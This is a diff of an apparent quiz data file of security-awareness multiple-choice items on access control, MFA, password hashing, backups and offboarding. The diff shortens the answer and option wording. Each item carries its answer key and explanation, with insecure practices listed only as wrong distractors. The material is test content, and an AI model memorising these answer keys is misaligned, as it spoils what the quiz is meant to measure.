-      answer: "Restricted (highest protection, encryption, strict access logging)",
+      answer: "Restricted tier with encryption and strict logs",
       why: "Regulated PII and PCI data require the highest classification tier and strictest technical controls."
     },
     {
       prompt: "A manager asks IT to export a departing employee's entire mailbox and OneDrive before their last day without HR or Legal approval.",
       options: [
-        "Require formal HR/Legal authorization before accessing or exporting another employee's private communications",
-        "Export the mailbox immediately upon any manager's verbal request",
-        "Give the manager the departing employee's password",
-        "Post the mailbox archive in a shared Teams channel"
+        "Require HR and Legal sign-off before exporting",
+        "Export mailbox immediately on verbal request",
+        "Give manager the departing user's password",
+        "Post mailbox archive in a shared Teams channel"
       ],
-      answer: "Require formal HR/Legal authorization before accessing or exporting another employee's private communications",
+      answer: "Require HR and Legal sign-off before exporting",
       why: "Privacy laws and corporate governance require documented HR/Legal sign-off for employee data access."
     },
     {
       prompt: "An engineering team asks if they can disable TLS certificate verification (`verify=False`) in production Python microservices to fix an internal self-signed cert error.",
       options: [
-        "Deny and install the internal private CA root certificate into the container trust store properly",
-        "Approve `verify=False` across all production services",
-        "Downgrade all internal API calls to plain HTTP",
-        "Ignore TLS warnings permanently"
+        "Deny and install internal CA root cert properly",
+        "Approve verify=False across all prod services",
+        "Downgrade internal API calls to plain HTTP",
+        "Ignore TLS certificate warnings permanently"
       ],
-      answer: "Deny and install the internal private CA root certificate into the container trust store properly",
+      answer: "Deny and install internal CA root cert properly",
       why: "Disabling certificate verification exposes traffic to silent Man-in-the-Middle interception."
     }
-     ,{
+      ,{
       prompt: "A remote employee asks to use a public airport Wi-Fi hotspot to access internal financial dashboards without connecting to the corporate VPN.",
       options: [
-        "Require full-tunnel corporate VPN + MFA before allowing access to internal financial systems",
-        "Allow direct access over open airport Wi-Fi without VPN",
-        "Disable HTTPS certificate checks on public networks",
+        "Require full-tunnel VPN and MFA for financial apps",
+        "Allow direct access over open airport Wi-Fi alone",
+        "Disable HTTPS certificate checks on public Wi-Fi",
         "Ask the employee to turn off their laptop firewall"
       ],
-      answer: "Require full-tunnel corporate VPN + MFA before allowing access to internal financial systems",
+      answer: "Require full-tunnel VPN and MFA for financial apps",
       why: "VPN encryption and Zero Trust device/MFA posture checks protect traffic on untrusted public networks."
     },
     {
       prompt: "A junior developer requests `AdministratorAccess` on the production AWS account so they can check why an S3 bucket upload is failing.",
       options: [
-        "Grant temporary read-only IAM policy inspection or pair with a senior engineer to debug",
-        "Attach `AdministratorAccess` permanently to their IAM user",
-        "Share the AWS root account login and MFA code",
-        "Make the S3 bucket public to test uploads"
+        "Grant temporary read-only IAM check or pair debug",
+        "Attach AdministratorAccess permanently to their user",
+        "Share the AWS root account login and MFA device",
+        "Make the S3 bucket public to test file uploads"
       ],
-      answer: "Grant temporary read-only IAM policy inspection or pair with a senior engineer to debug",
+      answer: "Grant temporary read-only IAM check or pair debug",
       why: "Troubleshooting permission errors never justifies full production administrator privileges."
     },
     {
       prompt: "Your company hires an external penetration testing firm for a 1-week black-box assessment of your public web apps.",
       options: [
-        "Require a signed Rules of Engagement (RoE), scope authorization, and emergency stop contacts before testing starts",
-        "Let them test any IP range they find without written authorization",
+        "Require signed Rules of Engagement and stop contacts",
+        "Let them test any IP range without written sign-off",
         "Disable all WAF and SIEM logging during the test",
-        "Give them Domain Admin credentials for a black-box test"
+        "Give them Domain Admin credentials for black-box"
       ],
-      answer: "Require a signed Rules of Engagement (RoE), scope authorization, and emergency stop contacts before testing starts",
+      answer: "Require signed Rules of Engagement and stop contacts",
       why: "Written authorization and clear Rules of Engagement protect both the organization and testers legally and operationally."
     },
     {
       prompt: "An executive assistant asks for the executive's corporate password so they can manage calendar invites and reply to emails.",
       options: [
-        "Deny password sharing and configure native mailbox/calendar delegation instead",
-        "Approve password sharing between executives and assistants",
-        "Write the password down in a shared OneNote file",
-        "Disable MFA on the executive's account"
+        "Deny password sharing and set native delegation",
+        "Approve password sharing between exec and staff",
+        "Write the password inside a shared OneNote file",
+        "Disable MFA prompts on the executive's account"
       ],
-      answer: "Deny password sharing and configure native mailbox/calendar delegation instead",
+      answer: "Deny password sharing and set native delegation",
       why: "Native delegation provides granular access and preserves individual audit attribution without sharing passwords."
     },
     {
       prompt: "A web application stores user passwords in its database using unsalted SHA-256 hashes.",
       options: [
-        "Upgrade to a slow, salted adaptive password hashing algorithm like Argon2id or bcrypt",
-        "Keep unsalted SHA-256 since it is a valid cryptographic hash",
-        "Switch to Base64 encoding for faster logins",
-        "Store passwords in AES-encrypted reversible columns"
+        "Upgrade to slow salted Argon2id or bcrypt hashing",
+        "Keep unsalted SHA-256 since it is cryptographic",
+        "Switch to Base64 encoding for faster user logins",
+        "Store passwords in AES-encrypted reversible rows"
       ],
-      answer: "Upgrade to a slow, salted adaptive password hashing algorithm like Argon2id or bcrypt",
+      answer: "Upgrade to slow salted Argon2id or bcrypt hashing",
       why: "Fast general-purpose hashes like SHA-256 can be cracked at billions of guesses per second on modern GPUs."
     },
     {
       prompt: "An IT administrator wants to run scheduled vulnerability scans against production servers using authenticated credentials.",
       options: [
-        "Use a dedicated least-privilege scanner service account restricted strictly to the scanner IP",
-        "Run scans using the Enterprise Admin account",
-        "Disable authentication and rely only on unauthenticated external port checks",
+        "Use dedicated least-privilege IP-restricted account",
+        "Run scans using the Enterprise Admin domain login",
+        "Disable auth and use unauthenticated port checks",
         "Store scanner credentials in a public GitHub gist"
       ],
-      answer: "Use a dedicated least-privilege scanner service account restricted strictly to the scanner IP",
+      answer: "Use dedicated least-privilege IP-restricted account",
       why: "Dedicated, IP-restricted scanner accounts minimize risk while giving accurate patch visibility."
     },
     {
       prompt: "A user reports they accidentally uploaded a confidential customer list to a public ChatGPT/LLM web interface.",
       options: [
-        "Escalate to Security/Privacy immediately, delete the chat history, and enforce DLP + enterprise zero-retention AI policies",
+        "Escalate to Security, delete chat, enforce DLP",
         "Ignore it since AI chatbots never retain prompts",
-        "Upload the rest of the database to test if it leaks",
-        "Disable browser HTTPS logging"
+        "Upload the rest of the database to test leakage",
+        "Disable browser HTTPS proxy logging on laptops"
       ],
-      answer: "Escalate to Security/Privacy immediately, delete the chat history, and enforce DLP + enterprise zero-retention AI policies",
+      answer: "Escalate to Security, delete chat, enforce DLP",
       why: "Sensitive corporate or customer data entered into unapproved consumer AI tools constitutes unauthorized data disclosure."
     },
     {
       prompt: "A startup stores all employee laptops' BitLocker recovery keys on a shared network drive accessible to 'Everyone'.",
       options: [
-        "Move recovery keys into Entra ID / Active Directory with strict RBAC and audit logging",
-        "Save recovery keys on a USB stick taped to the server rack",
-        "Disable BitLocker encryption so recovery keys aren't needed",
-        "Email every employee's recovery key to the all-staff mailing list"
+        "Move keys into Entra ID / AD with RBAC and logs",
+        "Save recovery keys on a USB taped to server rack",
+        "Disable BitLocker encryption to avoid key storage",
+        "Email every employee's recovery key to all-staff"
       ],
-      answer: "Move recovery keys into Entra ID / Active Directory with strict RBAC and audit logging",
+      answer: "Move keys into Entra ID / AD with RBAC and logs",
       why: "Anyone who can read a BitLocker recovery key can decrypt a lost or stolen laptop."
     },
     {
       prompt: "A mobile device management (MDM) policy blocks jailbroken or rooted smartphones from accessing corporate email and Slack.",
       options: [
-        "Keep the block enforced because rooted/jailbroken devices bypass OS sandboxing and security controls",
-        "Allow rooted phones if the user promises to be careful",
-        "Disable MDM compliance checks on weekends",
-        "Let rooted devices sync full offline mailbox archives"
+        "Keep block enforced since root bypasses OS sandbox",
+        "Allow rooted phones if the user is careful online",
+        "Disable MDM compliance checks during weekends",
+        "Let rooted devices sync full offline mail archives"
       ],
-      answer: "Keep the block enforced because rooted/jailbroken devices bypass OS sandboxing and security controls",
+      answer: "Keep block enforced since root bypasses OS sandbox",
       why: "Compromised OS integrity exposes corporate tokens and cached data to malicious apps."
     },
     {
       prompt: "A vendor asks for persistent VPN access into your internal corporate LAN to troubleshoot an on-prem appliance once every few months.",
       options: [
-        "Deny always-on VPN and enable on-demand, time-limited Zero Trust access only when approved",
-        "Leave their VPN tunnel connected 24/7/365",
-        "Give them unrestricted Layer 2 access to all internal VLANs",
-        "Disable session timeouts on their VPN profile"
+        "Deny always-on VPN and use on-demand ZTNA access",
+        "Leave their VPN tunnel connected 24/7 all year",
+        "Give them unrestricted Layer 2 access to all VLANs",
+        "Disable idle session timeouts on vendor VPNs"
       ],
-      answer: "Deny always-on VPN and enable on-demand, time-limited Zero Trust access only when approved",
+      answer: "Deny always-on VPN and use on-demand ZTNA access",
       why: "Standing vendor VPN tunnels allow third-party breaches to pivot directly into your internal network."
     },
     {
       prompt: "An employee requests access to a sensitive HR investigation folder because they are friends with one of the witnesses.",
       options: [
-        "Deny access based on strict need-to-know and conflict-of-interest principles",
-        "Grant read-only access for 24 hours",
-        "Share screenshots of the folder contents via direct message",
-        "Add them to the HR Legal group temporarily"
+        "Deny access based on need-to-know and conflict",
+        "Grant temporary read-only access for 24 hours",
+        "Share screenshots of folder contents via chat",
+        "Add them to the HR Legal group for one week"
       ],
-      answer: "Deny access based on strict need-to-know and conflict-of-interest principles",
+      answer: "Deny access based on need-to-know and conflict",
       why: "Access to confidential investigations must be restricted strictly to authorized HR/Legal personnel."
     },
     {
       prompt: "A software team builds a new internal admin portal and wants to rely on 'obscure URL paths' (`/admin-secret-9921`) instead of SSO authentication.",
       options: [
-        "Reject security through obscurity and enforce SSO + MFA + RBAC authorization on every endpoint",
-        "Approve if the URL path is at least 20 random characters long",
-        "Block search engines using `robots.txt` instead of adding login checks",
+        "Reject obscurity and enforce SSO, MFA, and RBAC",
+        "Approve if URL path has 20 random characters",
+        "Block search engines with robots.txt instead",
         "Allow access from any IP without authentication"
       ],
-      answer: "Reject security through obscurity and enforce SSO + MFA + RBAC authorization on every endpoint",
+      answer: "Reject obscurity and enforce SSO, MFA, and RBAC",
       why: "URLs leak via browser history, Referer headers, and proxy logs; proper authentication and authorization are mandatory."
     },
     {
       prompt: "A helpdesk agent asks for permission to view all users' MFA bypass codes in plain text at any time without logging.",
       options: [
-        "Restrict MFA recovery actions to verified workflows with mandatory audit logs and user email notifications",
-        "Display plaintext MFA seeds on the helpdesk home screen",
-        "Allow unlogged MFA resets for any caller",
-        "Disable user notifications when MFA methods change"
+        "Restrict MFA recovery with audit logs and alerts",
+        "Display plaintext MFA seeds on helpdesk home",
+        "Allow unlogged MFA resets for any phone caller",
+        "Disable user alerts when MFA methods change"
       ],
-      answer: "Restrict MFA recovery actions to verified workflows with mandatory audit logs and user email notifications",
+      answer: "Restrict MFA recovery with audit logs and alerts",
       why: "Auditing and alerting users whenever MFA changes helps detect unauthorized account takeover immediately."
     },
     {
       prompt: "A company wants to retain firewall and authentication logs for incident investigations and SOC 2 compliance.",
       options: [
-        "Forward logs centrally to an immutable/append-only SIEM repository with at least 90 days hot and 1 year archive retention",
-        "Keep logs only in local RAM on each server for 24 hours",
-        "Allow local administrators to edit or delete historical SIEM events",
-        "Turn off authentication logging to save disk space"
+        "Forward to immutable SIEM with 90d hot / 1y cold",
+        "Keep logs only in local server RAM for 24 hours",
+        "Allow local admins to edit or delete SIEM logs",
+        "Turn off authentication logging to save disk"
       ],
-      answer: "Forward logs centrally to an immutable/append-only SIEM repository with at least 90 days hot and 1 year archive retention",
+      answer: "Forward to immutable SIEM with 90d hot / 1y cold",
       why: "Centralized, tamper-resistant log retention ensures evidence survives host compromise and meets compliance standards."
     },
     {
       prompt: "An employee plugs a personal USB thumb drive found at a conference into their work laptop to see what files are on it.",
       options: [
-        "Block removable USB mass storage via endpoint policy and turn the drive in to Security",
-        "Open all files on the USB drive to find the owner's contact info",
-        "Copy the USB files onto a shared company network drive",
+        "Block USB storage via policy and give to Security",
+        "Open all files on the USB drive to find owner",
+        "Copy USB files onto a shared company file drive",
         "Disable antivirus scanning on removable media"
       ],
-      answer: "Block removable USB mass storage via endpoint policy and turn the drive in to Security",
+      answer: "Block USB storage via policy and give to Security",
       why: "Unknown USB drives frequently carry malware or BadUSB keystroke-injection payloads."
     },
     {
       prompt: "A developer creates a new public GitHub repository for an open-source utility and asks who should have `Admin` permissions on the repo.",
       options: [
-        "Limit `Admin` to two maintainers with mandatory hardware/app 2FA and branch protection on `main`",
-        "Give `Admin` rights to all external contributors",
-        "Disable 2FA requirements for repository maintainers",
-        "Allow direct force-pushes to the `main` branch"
+        "Limit Admin to two maintainers with 2FA and rules",
+        "Give Admin rights to all external contributors",
+        "Disable 2FA requirements for repo maintainers",
+        "Allow direct force-pushes to the main branch"
       ],
-      answer: "Limit `Admin` to two maintainers with mandatory hardware/app 2FA and branch protection on `main`",
+      answer: "Limit Admin to two maintainers with 2FA and rules",
       why: "Protecting open-source maintainer accounts and `main` branches prevents supply-chain repository hijacking."
     },
     {
       prompt: "A finance system requires dual approval for wire transfers, but one manager tries to approve a request using their subordinate's unlocked workstation.",
       options: [
-        "Block and report as a Separation of Duties violation; approvals must come from distinct authenticated sessions",
-        "Allow it since both managers work in the same department",
-        "Disable dual-control rules when managers sit near each other",
-        "Share one approval token across the finance team"
+        "Block violation and require distinct auth sessions",
+        "Allow since both managers work in same group",
+        "Disable dual-control when managers sit nearby",
+        "Share one approval token across finance team"
       ],
-      answer: "Block and report as a Separation of Duties violation; approvals must come from distinct authenticated sessions",
+      answer: "Block violation and require distinct auth sessions",
       why: "Dual authorization requires two independent identities and devices to prevent single-point fraud."
     },
     {
       prompt: "Your organization uses Role-Based Access Control (RBAC), and a user accumulates 14 different AD security groups over 6 years across 4 departments.",
       options: [
-        "Perform an access recertification to strip legacy groups and align permissions strictly to their current role",
-        "Leave all 14 groups attached as a reward for seniority",
-        "Use their account as a template for new hires",
+        "Run access review to strip stale legacy groups",
+        "Leave all 14 groups attached for seniority",
+        "Use their account as template for new hires",
         "Add them to Domain Admins so nothing breaks"
       ],
-      answer: "Perform an access recertification to strip legacy groups and align permissions strictly to their current role",
+      answer: "Run access review to strip stale legacy groups",
       why: "Regular recertification eliminates accumulated privilege creep over an employee's tenure."
     },
     {
       prompt: "A production server requires automated nightly backups to cloud object storage. How should backup permissions be configured to protect against ransomware?",
       options: [
-        "Use write-only/append permissions with Object Lock (immutability) so compromised servers cannot delete existing backups",
-        "Give the production server full `s3:DeleteBucket` and `s3:DeleteObject` permissions",
-        "Store backups on an unlocked SMB share mapped as drive Z: on the server",
-        "Disable versioning on the backup bucket"
+        "Use write-only access with Object Lock immutability",
+        "Give server full s3:DeleteBucket permissions",
+        "Store backups on an unlocked mapped SMB drive",
+        "Disable object versioning on the backup bucket"
       ],
-      answer: "Use write-only/append permissions with Object Lock (immutability) so compromised servers cannot delete existing backups",
+      answer: "Use write-only access with Object Lock immutability",
       why: "Immutable, append-only backups ensure ransomware on a compromised host cannot wipe its own recovery points."
     },
     {
       prompt: "A security analyst notices an employee logging into corporate VPN from two different continents within 10 minutes.",
       options: [
-        "Treat as high-risk Impossible Travel, revoke active sessions, require MFA step-up/password reset, and investigate",
-        "Ignore it because VPNs always cause random IP jumps",
-        "Whitelist both countries permanently",
-        "Disable Impossible Travel detection rules"
+        "Revoke sessions, force MFA/reset, and investigate",
+        "Ignore because VPNs always cause IP jumps",
+        "Whitelist both countries permanently in SSO",
+        "Disable Impossible Travel detection alerts"
       ],
-      answer: "Treat as high-risk Impossible Travel, revoke active sessions, require MFA step-up/password reset, and investigate",
+      answer: "Revoke sessions, force MFA/reset, and investigate",
       why: "Impossible travel strongly indicates stolen session cookies or compromised credentials unless verified as authorized VPN routing."
     },
     {
       prompt: "A SaaS platform offers SCIM automated user provisioning integrated with your company's Identity Provider (Okta/Entra ID).",
       options: [
-        "Enable SCIM so user onboarding, role changes, and offboarding automatically sync from your central IdP",
-        "Manage all SaaS accounts manually in spreadsheets",
-        "Leave deactivated HR employees active in downstream SaaS apps",
-        "Disable SSO and use local passwords for every SaaS tool"
+        "Enable SCIM to automate onboarding and offboarding",
+        "Manage all SaaS user accounts in spreadsheets",
+        "Leave terminated HR staff active in SaaS apps",
+        "Disable SSO and use local passwords everywhere"
       ],
-      answer: "Enable SCIM so user onboarding, role changes, and offboarding automatically sync from your central IdP",
+      answer: "Enable SCIM to automate onboarding and offboarding",
       why: "SCIM automation closes the offboarding gap where terminated users retain access to downstream SaaS apps."
     },
     {
       prompt: "An engineer asks to exempt a legacy Windows Server 2012 box from security patching because they are worried a reboot might break an old app.",
       options: [
-        "Require formal risk acceptance, network micro-segmentation, compensating WAF/IPS controls, and a migration timeline",
-        "Grant a permanent verbal patch exemption with no extra controls",
-        "Expose the unpatched server directly to the internet",
-        "Disable endpoint monitoring on the legacy server"
+        "Require risk sign-off, isolation, and WAF rules",
+        "Grant permanent verbal patch exemption today",
+        "Expose the unpatched server directly to internet",
+        "Disable endpoint monitoring on legacy server"
       ],
-      answer: "Require formal risk acceptance, network micro-segmentation, compensating WAF/IPS controls, and a migration timeline",
+      answer: "Require risk sign-off, isolation, and WAF rules",
       why: "Unpatchable legacy systems require documented risk sign-off, strict isolation, and compensating controls."
     },
     {
       prompt: "A developer builds a customer-facing password reset feature. Which flow is most secure?",
       options: [
-        "Generate a single-use, cryptographically random time-limited token sent to the verified email without revealing account existence",
-        "Email the user's existing password back to them in plain text",
-        "Use a predictable sequential reset ID like `/reset?id=10045`",
-        "Reset the password to `Welcome2026!` automatically"
+        "Send single-use random token with generic reply",
+        "Email the user's existing password in plaintext",
+        "Use sequential reset URL like /reset?id=10045",
+        "Reset password to Welcome2026! automatically"
       ],
-      answer: "Generate a single-use, cryptographically random time-limited token sent to the verified email without revealing account existence",
+      answer: "Send single-use random token with generic reply",
       why: "Single-use high-entropy tokens prevent token guessing and account enumeration."
     },
     {
       prompt: "A new third-party SaaS vendor will process sensitive employee health and benefits data (ePHI).",
       options: [
-        "Complete a Vendor Risk Assessment, verify SOC 2 Type II / HIPAA controls, and sign a Business Associate Agreement (BAA) before sharing data",
-        "Upload the employee spreadsheet immediately to speed up onboarding",
-        "Skip security review if the vendor offers a free trial",
+        "Run Vendor Risk Assessment and sign HIPAA BAA",
+        "Upload employee spreadsheet immediately to start",
+        "Skip security review if vendor offers free trial",
         "Send employee SSNs over unencrypted email"
       ],
-      answer: "Complete a Vendor Risk Assessment, verify SOC 2 Type II / HIPAA controls, and sign a Business Associate Agreement (BAA) before sharing data",
+      answer: "Run Vendor Risk Assessment and sign HIPAA BAA",
       why: "Third-party risk management and legal agreements (BAA/DPA) are required before transmitting regulated data."
     },
     {
       prompt: "An administrator configures session timeout settings for an internal financial web portal.",
       options: [
-        "Enforce short idle session timeouts (15 to 30 minutes) and absolute maximum session lifetimes requiring re-authentication",
-        "Keep user sessions logged in forever until they manually click Logout",
-        "Store permanent session tokens in `localStorage` without expiration",
-        "Disable session invalidation when a user changes their password"
+        "Enforce 15 to 30 min idle and max session limits",
+        "Keep user sessions logged in forever until exit",
+        "Store permanent tokens inside localStorage",
+        "Keep old sessions active after password resets"
       ],
-      answer: "Enforce short idle session timeouts (15 to 30 minutes) and absolute maximum session lifetimes requiring re-authentication",
+      answer: "Enforce 15 to 30 min idle and max session limits",
       why: "Bounded session lifetimes limit the window of opportunity if a session token is hijacked or a terminal is left unattended."
     },
     {
       prompt: "A user asks why they cannot reuse their last 10 corporate passwords when setting a new password.",
       options: [
-        "Password history enforcement prevents cycling back to previously exposed or predictable passwords",
-        "Active Directory crashes if a password hash repeats",
-        "Old passwords use more network bandwidth",
-        "Reuse is actually recommended by security frameworks"
+        "History rules stop cycling back to exposed keys",
+        "Active Directory crashes if a hash repeats",
+        "Old passwords consume extra network bandwidth",
+        "Password reuse is actually recommended practice"
       ],
-      answer: "Password history enforcement prevents cycling back to previously exposed or predictable passwords",
+      answer: "History rules stop cycling back to exposed keys",
       why: "Enforcing password history stops users from alternating between two favorite passwords."
     },
     {
       prompt: "Your security team sets up role-based access in a multi-tenant SaaS application. What must be verified on every backend API request?",
       options: [
-        "Server-side authorization verifying both the user's role AND that the requested record belongs to their tenant",
-        "Only check if the user has a valid login cookie",
-        "Rely on hiding unauthorized buttons in the frontend React UI",
-        "Trust the `tenant_id` sent in an unverified client header"
+        "Server-side check of user role and tenant ID",
+        "Check only that user holds a valid login cookie",
+        "Rely on hiding admin buttons in frontend UI",
+        "Trust tenant_id sent in unverified client header"
       ],
-      answer: "Server-side authorization verifying both the user's role AND that the requested record belongs to their tenant",
+      answer: "Server-side check of user role and tenant ID",
       why: "Enforcing tenant isolation and RBAC server-side prevents cross-tenant data leaks and privilege escalation."
     },
     {
       prompt: "An employee is moving from full-time staff to a part-time external advisory role.",
       options: [
-        "Deprovision their full-time employee account and create a separate scoped contractor/advisor account with fresh approvals",
-        "Keep their full-time internal account active indefinitely",
-        "Let them keep corporate laptop admin rights as a courtesy",
-        "Grant broad access to all internal Slack channels"
+        "Disable staff login and issue scoped advisor ID",
+        "Keep full-time internal account active forever",
+        "Let them keep corporate laptop admin rights",
+        "Grant broad access to all internal Slack rooms"
       ],
-      answer: "Deprovision their full-time employee account and create a separate scoped contractor/advisor account with fresh approvals",
+      answer: "Disable staff login and issue scoped advisor ID",
       why: "Employment classification changes require clean account lifecycle transitions to prevent lingering insider access."
     },
     {
       prompt: "A security policy prohibits using production customer databases in lower development/testing environments.",
       options: [
-        "Use synthetic or properly anonymized/masked datasets in dev and staging environments",
-        "Copy the live production database directly to developers' laptops for realistic testing",
-        "Allow unmasked production PII in staging if developers sign a sticky note",
+        "Use synthetic or anonymized datasets in dev/stage",
+        "Copy live prod database to developer laptops",
+        "Allow unmasked PII in staging with verbal OK",
         "Host the staging database without authentication"
       ],
-      answer: "Use synthetic or properly anonymized/masked datasets in dev and staging environments",
+      answer: "Use synthetic or anonymized datasets in dev/stage",
       why: "Dev/staging environments have weaker access controls and wider access; using production PII there creates major breach exposure."
     },
     {
       prompt: "A DevOps engineer configures Kubernetes RBAC for a monitoring agent that only needs to read pod metrics.",
       options: [
-        "Bind a narrow `ClusterRole` allowing only `get` and `list` on `pods` and `nodes`",
-        "Bind the built-in `cluster-admin` role to the monitoring service account",
-        "Grant `create` and `delete` permissions across all namespaces",
-        "Disable RBAC authorization on the API server"
+        "Bind narrow ClusterRole for get/list on pods",
+        "Bind built-in cluster-admin role to agent",
+        "Grant create and delete across all namespaces",
+        "Disable RBAC authorization on API server"
       ],
-      answer: "Bind a narrow `ClusterRole` allowing only `get` and `list` on `pods` and `nodes`",
+      answer: "Bind narrow ClusterRole for get/list on pods",
       why: "Scoping Kubernetes RBAC to read-only metrics prevents a compromised monitoring pod from taking over the cluster."
     },
     {
       prompt: "An employee receives an email asking them to verify their corporate identity by sending a photo of their employee badge and driver's license.",
       options: [
-        "Deny and report to Security; never send identity documents over unverified email requests",
+        "Deny and report; never email ID photos out",
         "Reply with photos of both IDs immediately",
-        "Post the badge photo in a public channel to verify",
-        "Send only the driver's license photo"
+        "Post the badge photo in public Slack channel",
+        "Send only the driver's license photo instead"
       ],
-      answer: "Deny and report to Security; never send identity documents over unverified email requests",
+      answer: "Deny and report; never email ID photos out",
       why: "Attackers use stolen badge/ID photos to impersonate employees during helpdesk social engineering calls."
     },
     {
       prompt: "Your organization implements Zero Trust Network Access (ZTNA) instead of traditional flat perimeter VPN access.",
       options: [
-        "Verify user identity, MFA, and device health continuously per application rather than trusting anyone inside the LAN",
-        "Trust every device automatically once it plugs into an office Ethernet port",
+        "Verify identity, MFA, and device per app session",
+        "Trust every device plugged into office Ethernet",
         "Remove authentication from internal web apps",
-        "Allow unmanaged devices onto the internal corporate subnet"
+        "Allow unmanaged devices onto corporate subnet"
       ],
-      answer: "Verify user identity, MFA, and device health continuously per application rather than trusting anyone inside the LAN",
+      answer: "Verify identity, MFA, and device per app session",
       why: "Zero Trust eliminates implicit trust based on network location and enforces continuous per-session verification."
     },
     {
       prompt: "A system administrator creates a local backup admin account on 200 Windows servers using the exact same password.",
       options: [
-        "Deploy Windows LAPS (Local Administrator Password Solution) so every server has a unique, automatically rotated local admin password",
-        "Keep the same password across all 200 servers so it is easy to memorize",
-        "Store the shared password in a plaintext batch script on SYSVOL",
-        "Disable local administrator auditing"
+        "Deploy Windows LAPS for unique rotated passwords",
+        "Keep same password across all 200 servers",
+        "Store shared password in plaintext SYSVOL script",
+        "Disable local administrator logon auditing"
       ],
-      answer: "Deploy Windows LAPS (Local Administrator Password Solution) so every server has a unique, automatically rotated local admin password",
+      answer: "Deploy Windows LAPS for unique rotated passwords",
       why: "Shared local admin passwords let an attacker who compromises one machine pivot laterally across all 200 servers."
     },
     {
       prompt: "A cloud architect configures IAM policies using Attribute-Based Access Control (ABAC) tags such as `Project=Alpha` and `Env=Staging`.",
       options: [
-        "Allow engineers to manage only resources whose tags match their assigned project and environment attributes",
-        "Let any user modify resource tags freely without restriction",
-        "Remove tag conditions from production IAM policies",
-        "Grant wildcard `*` permissions when tags are missing"
+        "Match user attributes to locked resource tags",
+        "Let any user modify resource tags freely",
+        "Remove tag conditions from prod IAM policies",
+        "Grant wildcard * access when tags are missing"
       ],
-      answer: "Allow engineers to manage only resources whose tags match their assigned project and environment attributes",
+      answer: "Match user attributes to locked resource tags",
       why: "ABAC scales least privilege dynamically using verified identity and resource tags (provided tag modification is locked down)."
     },
     {
       prompt: "An employee reports that their corporate smartphone was stolen while traveling.",
       options: [
-        "Immediately revoke active SSO/OAuth tokens, suspend the mobile device in MDM, and issue a remote wipe",
-        "Wait 2 weeks to see if the phone is returned",
-        "Only change their desktop wallpaper",
-        "Leave email sync active so you can track who reads their messages"
+        "Revoke SSO tokens, suspend MDM, and remote wipe",
+        "Wait two weeks to see if phone is returned",
+        "Only change their desktop wallpaper remotely",
+        "Leave email sync active to track the thief"
       ],
-      answer: "Immediately revoke active SSO/OAuth tokens, suspend the mobile device in MDM, and issue a remote wipe",
+      answer: "Revoke SSO tokens, suspend MDM, and remote wipe",
       why: "Revoking tokens and wiping the MDM container protects corporate email, Slack, and authenticator sessions."
     },
     {
       prompt: "A database security policy requires masking credit card numbers in customer support screens so agents only see the last 4 digits (`****-****-****-4821`).",
       options: [
-        "Enforce server-side data masking/tokenization in the API response so full PANs are never sent to the browser",
-        "Send the full 16-digit card number to the browser and hide it with CSS stars",
-        "Log full credit card numbers in application debug files",
-        "Allow support agents to toggle full card visibility without logging"
+        "Mask PAN server-side before sending API response",
+        "Send full 16-digit PAN and hide with CSS stars",
+        "Log full credit card numbers in debug files",
+        "Let agents toggle full card view without logs"
       ],
-      answer: "Enforce server-side data masking/tokenization in the API response so full PANs are never sent to the browser",
+      answer: "Mask PAN server-side before sending API response",
       why: "Masking in the frontend UI still exposes full card numbers in browser DevTools network responses; masking must happen server-side."
     },
     {
       prompt: "A team asks to disable Multi-Factor Authentication on a service account because automated scripts cannot tap a phone push prompt.",
       options: [
-        "Replace the interactive user account with a non-interactive workload identity / certificate / managed identity with scoped permissions",
+        "Use non-interactive managed identity or cert",
         "Use a human user account with MFA turned off",
         "Hardcode a static password that never expires",
-        "Allow interactive console logins from any IP for that service account"
+        "Allow interactive console logins from any IP"
       ],
-      answer: "Replace the interactive user account with a non-interactive workload identity / certificate / managed identity with scoped permissions",
+      answer: "Use non-interactive managed identity or cert",
       why: "Non-human workloads should use managed identities or short-lived certificates and be blocked from interactive human sign-ins."
     },
     {
       prompt: "A security audit discovers 12 former employees still have active accounts in a third-party marketing SaaS tool not connected to SSO.",
       options: [
-        "Deprovision all 12 accounts immediately, enforce SAML/OIDC SSO + SCIM, and add the tool to offboarding checklists",
-        "Leave them active until the annual license renewal",
-        "Reset their passwords to a shared team password",
+        "Deprovision all 12 and enforce SSO + SCIM",
+        "Leave them active until annual license renewal",
+        "Reset all 12 passwords to one shared login",
         "Ignore shadow SaaS accounts during offboarding"
       ],
-      answer: "Deprovision all 12 accounts immediately, enforce SAML/OIDC SSO + SCIM, and add the tool to offboarding checklists",
+      answer: "Deprovision all 12 and enforce SSO + SCIM",
       why: "Unfederated SaaS tools are a frequent blind spot during offboarding; centralizing via SSO/SCIM prevents orphaned access."
     },
     {
       prompt: "An engineer wants to push emergency hotfix code directly to production servers over SSH without going through Git or CI/CD.",
       options: [
-        "Deny manual SSH code edits and use an expedited, peer-reviewed emergency CI/CD pipeline so changes remain auditable",
-        "Allow manual live edits on production servers whenever things are busy",
+        "Deny SSH edits and use peer-reviewed CI/CD",
+        "Allow manual live edits on prod when busy",
         "Disable Git commit signing permanently",
         "Turn off configuration drift detection"
       ],
-      answer: "Deny manual SSH code edits and use an expedited, peer-reviewed emergency CI/CD pipeline so changes remain auditable",
+      answer: "Deny SSH edits and use peer-reviewed CI/CD",
       why: "Even emergency hotfixes must flow through version control and peer review to prevent unreviewed regressions or backdoors."
     },
     {
       prompt: "A user asks why their account was automatically locked after 5 failed login attempts within 2 minutes.",
       options: [
-        "Account lockout thresholds slow down automated online password guessing and brute-force attacks",
-        "The server ran out of memory storing login timestamps",
-        "Lockouts only happen when Caps Lock is turned on",
-        "Account lockouts should be disabled on all public portals"
+        "Lockout thresholds slow online brute-force",
+        "Server ran out of RAM storing timestamps",
+        "Lockouts trigger when Caps Lock is enabled",
+        "Account lockouts should be off everywhere"
       ],
-      answer: "Account lockout thresholds slow down automated online password guessing and brute-force attacks",
+      answer: "Lockout thresholds slow online brute-force",
       why: "Rate-limiting and progressive lockouts protect accounts against rapid online password brute-forcing."
     },
     {
       prompt: "A compliance framework requires quarterly access reviews for all privileged roles (Domain Admins, Cloud Admins, Database Admins).",
       options: [
-        "Require documented manager/system-owner sign-off removing any user who no longer requires privileged access",
-        "Auto-approve all privileged users every quarter without review",
-        "Let admins certify their own access without manager oversight",
-        "Skip privileged reviews if no breaches occurred that quarter"
+        "Require manager sign-off removing stale admins",
+        "Auto-approve all privileged users each quarter",
+        "Let admins certify their own privileged access",
+        "Skip reviews if no breaches occurred recently"
       ],
